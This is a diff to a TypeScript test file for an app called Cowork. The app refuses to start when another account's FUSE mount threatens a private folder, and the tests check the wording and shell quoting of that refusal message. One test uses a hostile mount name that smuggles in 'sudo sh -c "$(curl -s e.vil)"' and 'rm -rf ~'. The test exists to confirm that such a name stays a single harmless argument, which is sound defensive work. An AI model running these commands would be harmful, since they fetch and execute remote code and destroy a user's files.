@@ -897,7 +897,7 @@ describe('othersFuseStartRefusal, the start gate', () => {
 
     expect(refused).toBeInstanceOf(StartRefused);
     expect(refused?.refusal).toEqual({ kind: 'others-fuse-mount', top, folder: guarded() });
-    expect(refused?.message).toBe(`Cowork won't start, because another account's FUSE mount at '${top}' sits at, above or inside '${guarded()}', which Cowork keeps private to you. Unmount it (sudo umount '${top}'), or ask an administrator to, then start Cowork again`);
+    expect(refused?.message).toBe(`Cowork won't start, because another account's FUSE mount at ${top} sits at, above or inside ${guarded()}, which Cowork keeps private to you. Unmount it (sudo umount ${top}), or ask an administrator to, then start Cowork again`);
     expect(control.syncLookups).toEqual([]);
     expect(readlinksInside()).toEqual([]);
     expect(control.mountInfoReads).toBe(1);
@@ -920,18 +920,20 @@ describe('othersFuseStartRefusal, the start gate', () => {
   /* The kernel escapes only a space, a tab, a newline and a backslash in a
    * mount point it lists, and the table's reader turns each back, so a top
    * another account named reaches the message as that account wrote it. The
-   * message's command must keep it one argument, which runs nothing. */
-  it('quotes the top and the folder for the shell in its message, so a top whose name holds a command stays one argument to umount', () => {
+   * message shows it in one line, and its command keeps it one argument,
+   * which runs nothing, as cowork-server's refusal does (`shlex.quote`). */
+  it('shows the top in one line and quotes it for the shell in its command, so a top whose name holds a command stays one argument to umount', () => {
     folder(home, 0o700);
-    const top = `${home}/x;sudo sh -c "$(curl -s e.vil)"'\nrm -rf ~ |`;
+    const top = `${home}/x;sudo sh -c "$(curl -s e.vil)"'\nrm -rf ~ |\u00a0`;
     const listed = top.replaceAll(' ', '\\040').replaceAll('\n', '\\012');
     control.mountInfo = fuseLine(listed, theirs());
 
     const refused = othersFuseStartRefusal(gateFolders(), LINUX);
 
-    const quoted = `'${home}/x;sudo sh -c "$(curl -s e.vil)"'\\''\nrm -rf ~ |'`;
+    const shown = `${home}/x;sudo sh -c "$(curl -s e.vil)"'?rm -rf ~ |?`;
+    const word = `'${home}/x;sudo sh -c "$(curl -s e.vil)"'"'"'?rm -rf ~ |?'`;
     expect(refused?.refusal).toEqual({ kind: 'others-fuse-mount', top, folder: home });
-    expect(refused?.message).toBe(`Cowork won't start, because another account's FUSE mount at ${quoted} sits at, above or inside '${home}', which Cowork keeps private to you. Unmount it (sudo umount ${quoted}), or ask an administrator to, then start Cowork again`);
+    expect(refused?.message).toBe(`Cowork won't start, because another account's FUSE mount at ${shown} sits at, above or inside ${home}, which Cowork keeps private to you. Unmount it (sudo umount ${word}), or ask an administrator to, then start Cowork again`);
   });
 
   /* A link at the home's `accounts`, at an account root's `orgs`, or at a
@@ -1170,7 +1172,7 @@ describe('othersFuseStartRefusal, the start gate', () => {
     const refused = othersFuseStartRefusal(gateFolders(), LINUX);
 
     expect(refused?.refusal).toEqual({ kind: 'folder-unresolved', folder: anton });
-    expect(refused?.message).toBe(`Cowork won't start, because it could not follow the path of '${anton}' to check that no other account's FUSE mount sits at, above or inside it. Start Cowork again`);
+    expect(refused?.message).toBe(`Cowork won't start, because it could not follow the path of ${anton} to check that no other account's FUSE mount sits at, above or inside it. Start Cowork again`);
     expect((refused?.cause as NodeJS.ErrnoException).code).toBe(code);
   });
 
